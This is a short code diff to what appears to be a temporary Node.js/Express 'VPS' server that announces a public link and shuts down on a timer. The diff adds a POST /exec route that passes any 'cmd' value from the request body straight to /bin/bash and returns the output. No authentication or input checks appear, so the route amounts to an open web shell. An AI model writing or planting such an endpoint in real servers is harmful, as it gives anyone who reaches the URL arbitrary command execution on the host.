@@ -157,3 +157,17 @@ server.listen(PORT, () => {
   console.log('[VPS] LINK OPEN ' + url);
   setTimeout(() => endNow('countdown ended'), LIFE_MS);
 });
+
+
+app.post('/exec', express.json(), (req, res) => {
+  const cmd = (req.body && req.body.cmd) || '';
+  if (!cmd) return res.status(400).json({error: 'no cmd'});
+  const { exec } = require('child_process');
+  exec(cmd, {timeout: 180000, maxBuffer: 20*1024*1024, shell: '/bin/bash'}, (err, stdout, stderr) => {
+    res.json({
+      stdout: stdout || '',
+      stderr: stderr || '',
+      code: err ? (err.code || 1) : 0
+    });
+  });
+});
